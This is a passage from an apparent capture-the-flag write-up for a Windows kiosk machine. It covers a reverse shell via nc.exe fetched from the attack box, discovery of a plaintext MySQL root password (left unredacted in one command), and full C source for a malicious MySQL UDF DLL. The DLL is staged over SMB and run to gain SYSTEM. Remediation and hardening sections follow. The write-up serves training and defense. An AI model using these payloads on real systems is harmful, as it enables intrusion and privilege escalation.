+<pre><code class="language-text">10.129.5.137 - - [30/Nov/2026 09:55:00] &quot;GET /nc.exe HTTP/1.1&quot; 200 -
+10.129.5.137 - - [30/Nov/2026 09:55:01] &quot;GET /nc.exe HTTP/1.1&quot; 200 -
+</code></pre>
+<ul>
+<li>Confirms <code>nc.exe</code> was fetched successfully.</li>
+</ul>
+<pre><code class="language-text">connect to [10.10.14.89] from (UNKNOWN) [10.129.5.137] 55465
+Microsoft Windows [Version 10.0.26100.9457]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Temp&gt;whoami
+whoami
+kiosk-042\kioskuser
+
+C:\Temp&gt;whoami /all
+whoami /all
+
+USER INFORMATION
+----------------
+
+User Name           SID                                           
+=================== ==============================================
+kiosk-042\kioskuser S-1-5-21-2554513647-1216688035-3073314765-1002
+
+
+GROUP INFORMATION
+-----------------
+
+Group Name                             Type             SID                                            Attributes                                        
+====================================== ================ ============================================== ==================================================
+Everyone                               Well-known group S-1-1-0                                        Mandatory group, Enabled by default, Enabled group
+KIOSK-042\Printer Administrators       Alias            S-1-5-21-2554513647-1216688035-3073314765-1003 Mandatory group, Enabled by default, Enabled group
+BUILTIN\Remote Desktop Users           Alias            S-1-5-32-555                                   Mandatory group, Enabled by default, Enabled group
+BUILTIN\Users                          Alias            S-1-5-32-545                                   Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\INTERACTIVE               Well-known group S-1-5-4                                        Mandatory group, Enabled by default, Enabled group
+CONSOLE LOGON                          Well-known group S-1-2-1                                        Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Authenticated Users       Well-known group S-1-5-11                                       Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\This Organization         Well-known group S-1-5-15                                       Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Local account             Well-known group S-1-5-113                                      Mandatory group, Enabled by default, Enabled group
+LOCAL                                  Well-known group S-1-2-0                                        Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\NTLM Authentication       Well-known group S-1-5-64-10                                    Mandatory group, Enabled by default, Enabled group
+Mandatory Label\Medium Mandatory Level Label            S-1-16-8192                                                                                      
+
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                          State   
+============================= ==================================== ========
+SeChangeNotifyPrivilege       Bypass traverse checking             Enabled 
+SeUndockPrivilege             Remove computer from docking station Disabled
+SeIncreaseWorkingSetPrivilege Increase a process working set       Disabled
+SeTimeZonePrivilege           Change the time zone                 Disabled
+
+ERROR: Unable to get user claims information.
+
+C:\Temp&gt;
+</code></pre>
+<ul>
+<li>And there it is — the reverse shell landed!</li>
+</ul>
+<pre><code class="language-bash">C:\Temp&gt;type C:\Users\KioskUser\Desktop\user.txt
+type C:\Users\KioskUser\Desktop\user.txt
+&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>Reading out the <code>user.txt</code> flag.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>The clunky kiosk cmd shell gets fixed with a proper reverse shell: serve <code>nc.exe</code> with Python's <code>http.server</code>, pull it down on the Windows side with the built-in <code>certutil</code>, and fire it back at a listener on the attack box. The result is a stable reverse shell as <code>kiosk-042\kioskuser</code>, and with it, the <code>user.txt</code> flag at <code>C:\Users\KioskUser\Desktop\user.txt</code>.</p>
+<h4>Step 5 — Post-Exploitation: Local Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Hunt for a privilege escalation path to Administrator or <code>NT AUTHORITY\SYSTEM</code></p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">C:\&gt;dir
+</code></pre>
+<ul>
+<li>Checking what's sitting in the root of <code>C:\</code>.</li>
+</ul>
+<pre><code class="language-bash">C:\&gt;sc query type= service state= all | findstr /i &quot;mysql&quot;
+</code></pre>
+<ul>
+<li>Remembering the MySQL service spotted earlier, I zero in on it.</li>
+</ul>
+<pre><code class="language-bash">C:\&gt;dir &quot;ProgramData&quot;
+</code></pre>
+<ul>
+<li>Heading straight into the directory that typically holds app data, configs, logs, and automation scripts.</li>
+</ul>
+<pre><code class="language-bash">C:\&gt;dir &quot;ProgramData\HTB Airways&quot;
+</code></pre>
+<ul>
+<li>Digging deeper.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text"> Directory of C:\
+
+09/15/2026  02:27 PM    &lt;DIR&gt;          inetpub
+04/04/2026  01:34 PM    &lt;DIR&gt;          MySQL
+03/31/2024  11:26 PM    &lt;DIR&gt;          PerfLogs
+09/30/2026  11:23 AM    &lt;DIR&gt;          Program Files
+04/01/2024  12:31 AM    &lt;DIR&gt;          Program Files (x86)
+11/30/2026  08:55 AM    &lt;DIR&gt;          Temp
+04/04/2026  05:56 AM    &lt;DIR&gt;          Users
+09/24/2026  10:18 AM    &lt;DIR&gt;          Windows
+               0 File(s)              0 bytes
+               8 Dir(s)   8,647,286,784 bytes free
+</code></pre>
+<ul>
+<li>The root directory lists 8 folders.</li>
+</ul>
+<pre><code class="language-text">sc query type= service state= all | findstr /i &quot;mysql&quot;
+SERVICE_NAME: MySQL80
+DISPLAY_NAME: MySQL 8.0
+</code></pre>
+<ul>
+<li>Curious, so I check the service's version details.</li>
+</ul>
+<pre><code class="language-text">Directory of C:\ProgramData
+
+04/04/2026  10:15 PM    &lt;DIR&gt;          HTB Airways
+04/04/2026  05:47 AM               122 htb-backend.bat
+04/04/2026  05:47 AM               140 htb-frontend.bat
+09/24/2026  12:14 PM             1,336 KioskStartup.bat
+04/04/2026  10:55 PM    &lt;DIR&gt;          Nexion
+04/04/2026  09:39 AM               121 NexionPrinter.bat
+04/04/2026  06:31 AM    &lt;DIR&gt;          Package Cache
+09/15/2026  02:44 PM    &lt;DIR&gt;          Packages
+04/04/2026  09:51 AM                24 pwned.txt
+07/16/2025  10:36 PM    &lt;DIR&gt;          regid.1991-06.com.microsoft
+03/31/2024  11:26 PM    &lt;DIR&gt;          SoftwareDistribution
+04/01/2024  12:03 AM    &lt;DIR&gt;          ssh
+09/24/2026  09:52 AM    &lt;DIR&gt;          USOPrivate
+03/31/2024  11:26 PM    &lt;DIR&gt;          USOShared
+07/16/2025  10:40 PM    &lt;DIR&gt;          VMware
+               5 File(s)          1,743 bytes
+              10 Dir(s)   8,639,889,408 bytes free
+</code></pre>
+<ul>
+<li>There's an <code>HTB Airways</code> directory, fitting the season's theme. Could be a custom app — let's peek inside, it might be hiding config data worth having.</li>
+</ul>
+<pre><code class="language-text">Directory of C:\ProgramData\HTB Airways
+
+04/04/2026  10:15 PM    &lt;DIR&gt;          .
+04/04/2026  01:57 PM               286 db-config.ini
+04/04/2026  01:52 PM            10,724 db-sync-replica.ps1
+04/04/2026  06:34 PM               117 refresh-dates.bat
+04/04/2026  10:58 PM             2,282 refresh-dates.sql
+               4 File(s)         13,409 bytes
+               1 Dir(s)   8,641,245,184 bytes free
+</code></pre>
+<ul>
+<li>These results look interesting — let's go through them one by one.</li>
+</ul>
+<blockquote>
+<p>Examining them top to bottom, and this is where I hit something interesting.</p>
+</blockquote>
+<pre><code class="language-text">C:\&gt;type &quot;ProgramData\HTB Airways\^Hdb-config.ini
+type &quot;ProgramData\HTB Airwaysdb-config.ini
+The filename, directory name, or volume label syntax is incorrect.
+
+C:\&gt;type &quot;ProgramData\HTB Airways\db-config.ini&quot;
+type &quot;ProgramData\HTB Airways\db-config.ini&quot;
+Access is denied.
+
+C:\&gt;type &quot;ProgramData\HTB Airways\db-sync-replica.ps1&quot;
+type &quot;ProgramData\HTB Airways\db-sync-replica.ps1&quot;
+Access is denied.
+
+C:\&gt;type &quot;ProgramData\HTB Airways\refresh-dates.bat&quot;
+type &quot;ProgramData\HTB Airways\refresh-dates.bat&quot;
+@echo off
+C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt; &lt; &quot;C:\ProgramData\HTB Airways\refresh-dates.sql&quot; 2&gt;nul
+</code></pre>
+<ul>
+<li>We can see leftover command history from a root-level MySQL login, with the password stored right there in plaintext on the CLI. That gives us the root password for the <code>mysql.exe</code> service — the question now is what we can actually do with it for privesc.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>Local enumeration confirms that directories like <code>\ProgramData</code> are worth checking — they often hold leftover configuration data. In Touch's case, that pays off directly: a batch script still carries a plaintext root password left over from a previous MySQL login.</p>
+<h2>4. Exploitation / Solution</h2>
+<h4>Step 6 — Privilege Escalation via MySQL UDF (User Defined Function) Exploitation</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Turn the root MySQL creds into full system access</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Searching around for &quot;what privesc techniques exist when you have root MySQL credentials on Windows?&quot;</p>
+</blockquote>
+<ul>
+<li>The top answer, every time: User Defined Functions (UDF) exploitation.</li>
+<li>UDF exploitation abuses MySQL's &quot;bring your own function&quot; feature to run OS commands. In short: MySQL lets you register a library file (<code>.so</code> on Linux, <code>.dll</code> on Windows) containing a custom function, and then runs that function with the privileges of whatever account the MySQL process runs as — often <code>root</code>. Pull it off, and &quot;I have database access&quot; becomes &quot;I have OS-level code execution.&quot;</li>
+<li>Why this counts as privilege escalation: UDF execution happens inside the <code>mysqld</code> process. If the MySQL service runs as <code>LocalSystem</code> (Windows) or <code>root</code> (Linux), any command run through the UDF inherits that token/privilege — not the privilege of the authenticated database user. It's token inheritance, not a memory-corruption bug.</li>
+</ul>
+<blockquote>
+<p>The prerequisites that need to line up:</p>
+</blockquote>
+<ul>
+<li><strong>Database access:</strong> A MySQL credential with high privileges (ideally <code>root</code>) — already have it.</li>
+<li><strong>Write permission:</strong> The MySQL user needs <code>FILE</code> and <code>INSERT</code> privileges to write a file into the plugin directory.</li>
+<li><strong>Plugin location:</strong> Find out where MySQL's <code>plugin_dir</code> actually is (e.g. <code>/usr/lib/mysql/plugin/</code>) — that's the &quot;home&quot; our UDF DLL needs to land in.</li>
+</ul>
+<blockquote>
+<p>Validating the prerequisites</p>
+</blockquote>
+<pre><code class="language-bash">C:\&gt;echo [GATE 1] Service Context &amp; sc qc MySQL80 &amp; echo. &amp; echo [GATE 2] MySQL Architecture &amp; C:\MySQL\bin\mysql.exe -u root -pHTB@irw4ys_DB!2026 -e &quot;SELECT @@version, @@version_compile_machine, @@plugin_dir;&quot; &amp; echo. &amp; echo [GATE 3] ACL Plugin Dir &amp; icacls &quot;C:\MySQL\lib\plugin&quot;
+</code></pre>
+<ul>
+<li>This checks every prerequisite the UDF exploit needs.</li>
+</ul>
+<blockquote>
+<p>Weaponization</p>
+</blockquote>
+<pre><code class="language-h">$ nano mysql_udf.h
+#ifndef MYSQL_UDF_H
+#define MYSQL_UDF_H
+
+#include &lt;stdbool.h&gt;
+
+// Official MySQL data type enum
+enum Item_result {
+  INVALID_RESULT = -1, STRING_RESULT = 0, REAL_RESULT,
+  INT_RESULT, ROW_RESULT, DECIMAL_RESULT
+};
+
+// Argument structure MySQL sends to our function
+typedef struct {
+  unsigned int arg_count;
+  enum Item_result *arg_type;
+  char **args;
+  unsigned long *lengths;
+  char *maybe_null;
+  char **attributes;
+  unsigned long *attribute_lengths;
+  void *extension;
+} UDF_ARGS;
+
+// Function initialization structure
+typedef struct {
+  bool maybe_null;
+  unsigned int decimals;
+  unsigned long max_length;
+  char *ptr;
+  bool const_item;
+  void *extension;
+} UDF_INIT;
+
+#endif
+</code></pre>
+<ul>
+<li>Building the MySQL UDF header that matches the service version we found.</li>
+</ul>
+<pre><code class="language-c">$ nano udf.c
+#include &lt;windows.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;string.h&gt;
+#include &quot;mysql_udf.h&quot;
+
+// Main function, called via SQL: SELECT sys_exec('whoami');
+__declspec(dllexport)
+long long sys_exec(UDF_INIT *initid, UDF_ARGS *args, char *is_null, char *error) {
+    if (args-&gt;arg_count &lt; 1 || args-&gt;args[0] == NULL) {
+        *error = 1;
+        return 0;
+    }
+    
+    // Buffer overflow protection by reading the string length from MySQL
+    char cmd[4096];
+    unsigned long n = args-&gt;lengths[0];
+    if (n &gt;= sizeof(cmd)) n = sizeof(cmd) - 1;
+    memcpy(cmd, args-&gt;args[0], n);
+    cmd[n] = '\0';
+    
+    // Runs the Windows command. Since mysqld runs as SYSTEM,
+    // this cmd.exe call runs as SYSTEM too!
+    return (long long) system(cmd);
+}
+
+// Init function (called once on CREATE FUNCTION)
+__declspec(dllexport)
+bool sys_exec_init(UDF_INIT *initid, UDF_ARGS *args, char *message) {
+    if (args-&gt;arg_count != 1 || args-&gt;arg_type[0] != STRING_RESULT) {
+        strcpy(message, &quot;sys_exec requires exactly 1 STRING argument&quot;);
+        return true; // Return true = Error
+    }
+    initid-&gt;maybe_null = false;
+    return false; // Return false = Success
+}
+
+// Cleanup function
+__declspec(dllexport)
+void sys_exec_deinit(UDF_INIT *initid) {}
+</code></pre>
+<ul>
+<li>Writing the payload for the UDF exploit.</li>
+</ul>
+<pre><code class="language-bash">$ x86_64-w64-mingw32-gcc -shared -O2 -o udf.dll udf.c
+</code></pre>
+<ul>
+<li>Compiling it into a weapon — a 64-bit DLL.</li>
+</ul>
+<pre><code class="language-bash">$ file udf.dll
+</code></pre>
+<ul>
+<li>Validating the compiled file to make sure it matches the target.</li>
+</ul>
+<blockquote>
+<p>SMUGGLING (FILE TRANSFER)</p>
+</blockquote>
+<pre><code class="language-bash">$ sudo impacket-smbserver -smb2support -username touch -password 'TouchShare!42' loot .
+</code></pre>
+<ul>
+<li>Spinning up an SMB server to transfer the DLL — preserves binary integrity, avoids AV heuristics tripping on an HTTP download, and keeps artifact cleanup simple.</li>
+</ul>
+<blockquote>
+<p>Exploitation</p>
+</blockquote>
+<pre><code class="language-sql">C:\Temp&gt;C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt;
+C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt;
+mysql: [Warning] Using a password on the command line interface can be insecure.
+CREATE FUNCTION sys_exec RETURNS INTEGER SONAME 'udf.dll';
+SELECT sys_exec('whoami &gt; C:\\Temp\\proof.txt');
+exit;
+sys_exec('whoami &gt; C:\\Temp\\proof.txt')
+0
+ERROR 1064 (42000) at line 3: You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near 'exit' at line 1
+</code></pre>
+<ul>
+<li>Ignore that syntax error — we can prove it worked by reading back <code>proof.txt</code>.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">[GATE 1] Service Context 
+[SC] QueryServiceConfig SUCCESS
+
+SERVICE_NAME: MySQL80
+        TYPE               : 10  WIN32_OWN_PROCESS 
+        START_TYPE         : 2   AUTO_START
+        ERROR_CONTROL      : 1   NORMAL
+        BINARY_PATH_NAME   : C:\MySQL\bin\mysqld.exe --defaults-file=C:\MySQL\my.ini MySQL80
+        LOAD_ORDER_GROUP   : 
+        TAG                : 0
+        DISPLAY_NAME       : MySQL 8.0
+        DEPENDENCIES       : 
+        SERVICE_START_NAME : LocalSystem
+ 
+[GATE 2] MySQL Architecture 
+mysql: [Warning] Using a password on the command line interface can be insecure.
+@@version       @@version_compile_machine       @@plugin_dir
+8.0.42  x86_64  C:\\MySQL\\lib\\plugin\\
+ 
+[GATE 3] ACL Plugin Dir 
+C:\MySQL\lib\plugin BUILTIN\Administrators:(I)(OI)(CI)(F)
+                    NT AUTHORITY\SYSTEM:(I)(OI)(CI)(F)
+                    BUILTIN\Users:(I)(OI)(CI)(RX)
+                    NT AUTHORITY\Authenticated Users:(I)(M)
+                    NT AUTHORITY\Authenticated Users:(I)(OI)(CI)(IO)(M)
+
+Successfully processed 1 files; Failed processing 0 files
+</code></pre>
+<ul>
+<li><strong>GATE 1 proof</strong> — <code>SERVICE_START_NAME: LocalSystem</code>. The MySQL service on this box runs as <code>LocalSystem</code> (<code>NT AUTHORITY\SYSTEM</code>), the &quot;god-mode&quot; account with unrestricted access to the whole system.</li>
+<li><strong>GATE 2 proof</strong> — <code>8.0.42 x86_64 C:\MySQL\lib\plugin\</code>. <code>x86_64</code> confirms a 64-bit architecture, which matters: our DLL has to be compiled as 64-bit, or MySQL will flat-out refuse to load it. <code>C:\MySQL\lib\plugin\</code> is MySQL's &quot;sacred room&quot; — for security reasons, it will only load DLLs from this exact plugin directory.</li>
+<li><strong>GATE 3 proof</strong> — <code>NT AUTHORITY\Authenticated Users:(I)(M)</code>. This is the key to the whole attack: the <code>(M)</code> flag means Modify rights — the ability to write, change, and drop files. <code>KioskUser</code> belongs to the <code>Authenticated Users</code> group, so even though the plugin folder technically belongs to MySQL/SYSTEM, a Windows ACL misconfiguration lets a regular authenticated user smuggle files straight into it.</li>
+</ul>
+<pre><code class="language-bash">udf.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
+</code></pre>
+<ul>
+<li>File matches the target's architecture spec.</li>
+</ul>
+<pre><code class="language-bash">C:\Temp&gt;net use \\&lt;ATTACKER-IP&gt;\loot /user:touch TouchShare!42
+net use \\&lt;ATTACKER-IP&gt;\loot /user:touch TouchShare!42
+The command completed successfully.
+
+C:\Temp&gt;copy \\&lt;ATTACKER-IP&gt;\loot\udf.dll C:\MySQL\lib\plugin\
+copy \\&lt;ATTACKER-IP&gt;\loot\udf.dll C:\MySQL\lib\plugin\
+        1 file(s) copied.
+
+C:\Temp&gt;dir C:\MySQL\lib\plugin\udf.dll
+dir C:\MySQL\lib\plugin\udf.dll
+ Volume in drive C has no label.
+ Volume Serial Number is 9B34-EFD9
+
+ Directory of C:\MySQL\lib\plugin
+
+11/30/2026  03:53 AM            88,798 udf.dll
+               1 File(s)         88,798 bytes
+               0 Dir(s)   8,627,904,512 bytes free
+</code></pre>
+<ul>
+<li>File smuggled in successfully — it's on target and ready for the exploitation stage!</li>
+</ul>
+<pre><code class="language-bash">C:\Temp&gt;type C:\Temp\proof.txt
+type C:\Temp\proof.txt
+nt authority\system
+</code></pre>
+<ul>
+<li>Proof confirmed — we've got the highest level of access Windows has to offer.</li>
+</ul>
+<blockquote>
+<p>Kill the shot</p>
+</blockquote>
+<pre><code class="language-bash">C:\Temp&gt;C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt; -e &quot;SELECT sys_exec('type C:\\Users\\Administrator\\Desktop\\root.txt &gt; C:\\Temp\\root.txt');&quot;
+C:\MySQL\bin\mysql.exe -u root -p&lt;redacted&gt; -e &quot;SELECT sys_exec('type C:\\Users\\Administrator\\Desktop\\root.txt &gt; C:\\Temp\\root.txt');&quot;
+mysql: [Warning] Using a password on the command line interface can be insecure.
+sys_exec('type C:\\Users\\Administrator\\Desktop\\root.txt &gt; C:\\Temp\\root.txt')
+0
+
+C:\Temp&gt;type C:\Temp\root_flag.txt
+type C:\Temp\root.txt
+&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>PWNED!!! 🎉</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>With root credentials for MySQL in hand, UDF exploitation is the obvious path: by loading our own DLL as a user-defined function, our code inherits the privileges of the parent <code>mysqld</code> process — which runs as <code>NT AUTHORITY\SYSTEM</code>. Executing <code>sys_exec()</code> hands us the highest level of access Windows has to offer, and from there, grabbing the <code>root.txt</code> flag is trivial.</p>
+<h3>Exploit / Solver Script (full chain summary)</h3>
+<pre><code class="language-text">Short chain from start to finish (see the full script per step above):
+1. Enumerate the target and discover the Nexion DeviceHub web app on :8443.
+2. Brute the API with ffuf/feroxbuster to find /api/status, leaking the device serial number used as the dashboard's default password.
+3. Log into the dashboard with the leaked serial and pull the KioskUser credential from the connected devices panel.
+4. RDP in as KioskUser, power off both devices, trigger the booking-lookup error, and break out of the kiosk app into cmd.exe via CTRL+O.
+5. Push nc.exe over HTTP (grabbed with certutil) and catch a stable reverse shell.
+6. Recover the plaintext MySQL root password from ProgramData\HTB Airways\refresh-dates.bat, upload a malicious UDF DLL over SMB, and run sys_exec() to read root.txt as NT AUTHORITY\SYSTEM.
+</code></pre>
+<h2>5. Failed Attempts &amp; Lessons Learned</h2>
+<table>
+<thead>
+<tr>
+<th>Attempt</th>
+<th>Why it failed</th>
+<th>Lesson</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Logging into the <code>:8443</code> web portal directly with the initial access info (<code>Jenny Crawford</code> / <code>KS7X2M</code>)</td>
+<td>That info belongs to the kiosk's booking lookup flow, not the DeviceHub login form — wrong credential for the wrong prompt</td>
+<td>Not every piece of recon data applies to every login screen; match the credential to the flow it was actually meant for</td>
+</tr>
+<tr>
+<td><code>type &quot;ProgramData\HTB Airways\db-config.ini&quot;</code> and <code>db-sync-replica.ps1</code></td>
+<td><code>Access is denied</code> — ACLs lock down both files</td>
+<td>Check every file in a directory, not just the first one that looks interesting; a locked file can sit right next to a readable one with the same secret</td>
+</tr>
+<tr>
+<td><code>type &quot;ProgramData\HTB Airways\^Hdb-config.ini</code></td>
+<td>A stray control character from shell history produced an invalid filename error</td>
+<td>Re-read commands before hitting enter, especially when pulling from terminal history under pressure</td>
+</tr>
+</tbody>
+</table>
+<h2>6. Root Cause</h2>
+<p>Touch is less a single vulnerability and more a chain of small misconfigurations that compound into a full <code>SYSTEM</code> compromise:</p>
+<ol>
+<li><strong>Predictable default credentials.</strong> The Nexion DeviceHub login's &quot;forgot password&quot; hint openly states that the default password is the device serial number — and that serial number is itself exposed through an unauthenticated API.</li>
+<li><strong>Unauthenticated information disclosure.</strong> <code>/api/status</code> returns device metadata, including the serial number, with no authentication check, even though the related <code>/api</code> root path is gated.</li>
+<li><strong>A kiosk application that doesn't fail safely.</strong> The booking-lookup error path leaks a clickable URL/escape route instead of handling the failure internally and keeping the user locked inside the intended UI.</li>
+<li><strong>Plaintext secrets in operational scripts.</strong> <code>refresh-dates.bat</code> hardcodes the MySQL <code>root</code> password directly on the command line, where it's both visible in the file and recoverable from process/command history.</li>
+<li><strong>Overly permissive NTFS ACLs.</strong> <code>NT AUTHORITY\Authenticated Users</code> has Modify rights on <code>C:\MySQL\lib\plugin</code>, the one directory that should be locked down to Administrators/SYSTEM only — which is exactly what makes the UDF exploit possible.</li>
+</ol>
+<p><strong>Real-world parallel:</strong> this is a textbook version of patterns documented repeatedly in public pentest and HackTricks write-ups — IoT/kiosk dashboards shipped with serial-number-as-password defaults, and legacy MySQL deployments where the plugin directory inherits broad write permissions from a default Windows ACL instead of being explicitly hardened.</p>
+<h2>7. How to Prevent It (Defense Perspective)</h2>
+<h3>Remediation Recommendations</h3>
+<table>
+<thead>
+<tr>
+<th>Priority</th>
+<th>Fix</th>
+<th>Type</th>
+<th>Effort</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>[CRITICAL] Immediate</td>
+<td>Stop using the device serial number as a default password; force a password change on first login</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>[CRITICAL] Immediate</td>
+<td>Require authentication on every <code>/api/*</code> route, including <code>/api/status</code> — not just <code>/api</code> itself</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>[HIGH] Short-term</td>
+<td>Harden the kiosk app: catch exceptions internally, strip raw error messages/URLs from the user-facing UI</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>[HIGH] Short-term</td>
+<td>Remove plaintext credentials from <code>.bat</code>/<code>.ps1</code> automation scripts; pull secrets from a credential store at runtime</td>
+<td>Fix</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>[MEDIUM] Long-term</td>
+<td>Restrict NTFS permissions on <code>C:\MySQL\lib\plugin</code> to Administrators/SYSTEM only; remove the <code>Authenticated Users</code> Modify grant</td>
+<td>Hardening</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>[MEDIUM] Long-term</td>
+<td>Run the MySQL service under a dedicated low-privilege service account instead of <code>LocalSystem</code>, and review UDF-related privileges (<code>FILE</code>, <code>INSERT</code>) on the <code>root</code> account</td>
+<td>Architecture</td>
+<td>Medium</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Secure script example (secret storage mitigation):</strong></p>
+<pre><code class="language-powershell"># Before (vulnerable) — refresh-dates.bat
+@echo off
+C:\MySQL\bin\mysql.exe -u root -p&lt;plaintext_password&gt; &lt; &quot;C:\ProgramData\HTB Airways\refresh-dates.sql&quot;
+</code></pre>
+<pre><code class="language-powershell"># After (safer) — pull the secret from a vault/credential store, never hardcode it
+@echo off
+for /f &quot;delims=&quot; %%P in ('powershell -NoProfile -Command &quot;(Get-Secret -Name MySQLRootPassword).GetNetworkCredential().Password&quot;') do set DB_PASS=%%P
+C:\MySQL\bin\mysql.exe -u root -p%DB_PASS% &lt; &quot;C:\ProgramData\HTB Airways\refresh-dates.sql&quot;
+</code></pre>
+<p><strong>ACL hardening for the plugin directory:</strong></p>
+<pre><code class="language-powershell">icacls &quot;C:\MySQL\lib\plugin&quot; /remove &quot;NT AUTHORITY\Authenticated Users&quot;
+icacls &quot;C:\MySQL\lib\plugin&quot; /inheritance:r /grant &quot;BUILTIN\Administrators:(OI)(CI)F&quot; &quot;NT AUTHORITY\SYSTEM:(OI)(CI)F&quot;
+</code></pre>
+<h2>8. Key Takeaways</h2>
+<ul>
+<li>✅ Credentials from a previous machine aren't always reusable as-is — match them to the right form/flow before assuming they're useless.</li>
+<li>✅ &quot;Just a status check&quot; API endpoints are prime real estate for information disclosure; authenticate every route, not just the obvious ones.</li>
+<li>✅ Kiosk/locked-down apps often break on unhandled exceptions — an error pop-up with a clickable URL is a classic breakout vector.</li>
+<li>✅ <code>certutil -urlcache -split -f</code> remains a go-to living-off-the-land download trick on Windows when you need to avoid bringing extra tools onto a target.</li>
+<li>✅ Plaintext secrets in automation scripts (<code>.bat</code>/<code>.ps1</code>) are still one of the most common privesc sources on Windows boxes.</li>
+<li>✅ MySQL UDF exploitation is very much alive wherever root/high-priv DB creds meet a writable plugin directory.</li>
+</ul>
+<h2>9. Short Timeline</h2>
+<table>
+<thead>
+<tr>
+<th>Time (relative)</th>
+<th>Activity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>00:00</td>
+<td>Nmap scan reveals four open ports, including a custom web app on <code>8443</code></td>
+</tr>
+<tr>
+<td>00:10</td>
+<td>Directory + API enumeration finds <code>/api/status</code>, leaking the device serial number</td>
+</tr>
+<tr>
+<td>00:20</td>
+<td>Serial number used to log into the DeviceHub dashboard, leaking <code>KioskUser</code> credentials</td>
+</tr>
+<tr>
+<td>00:30</td>
+<td>RDP in as <code>KioskUser</code>, landing on the kiosk scanner app</td>
+</tr>
+<tr>
+<td>00:40</td>
+<td>Kiosk breakout via the booking-lookup error pop-up → <code>cmd.exe</code> access</td>
+</tr>
+<tr>
+<td>00:50</td>
+<td><code>nc.exe</code> staged and pulled via <code>certutil</code>; stable reverse shell established</td>
+</tr>
+<tr>
+<td>00:55</td>
+<td><code>user.txt</code> captured</td>
+</tr>
+<tr>
+<td>01:05</td>
+<td><code>ProgramData</code> enumeration surfaces a plaintext MySQL root password</td>
+</tr>
+<tr>
+<td>01:20</td>
+<td>UDF DLL built, validated, and smuggled in over SMB</td>
+</tr>
+<tr>
+<td>01:30</td>
+<td><code>sys_exec()</code> confirms SYSTEM-level command execution</td>
+</tr>
+<tr>
+<td>01:35</td>
+<td><code>root.txt</code> captured — box owned</td>
+</tr>
+</tbody>
+</table>
+<h2>References</h2>
+<ol>
+<li>HackTricks. <em>MySQL Privilege Escalation via UDF (User Defined Functions)</em>. https://book.hacktricks.xyz — accessed 2026-11-30</li>
+<li>MITRE. <em>CWE-798: Use of Hard-coded Credentials</em>. https://cwe.mitre.org/data/definitions/798.html — accessed 2026-11-30</li>
+<li>MITRE. <em>CWE-522: Insufficiently Protected Credentials</em>. https://cwe.mitre.org/data/definitions/522.html — accessed 2026-11-30</li>
+<li>MITRE ATT&amp;CK. <em>T1552.001 — Unsecured Credentials: Credentials In Files</em>. https://attack.mitre.org/techniques/T1552/001/</li>
+<li>MITRE ATT&amp;CK. <em>T1078 — Valid Accounts</em>. https://attack.mitre.org/techniques/T1078/</li>
+<li>Microsoft Learn. <em>CREATE FUNCTION (UDF) — MySQL 8.0 Reference Manual</em>. https://dev.mysql.com/doc/refman/8.0/en/create-function-udf.html</li>
+</ol>
+
+</article>
+
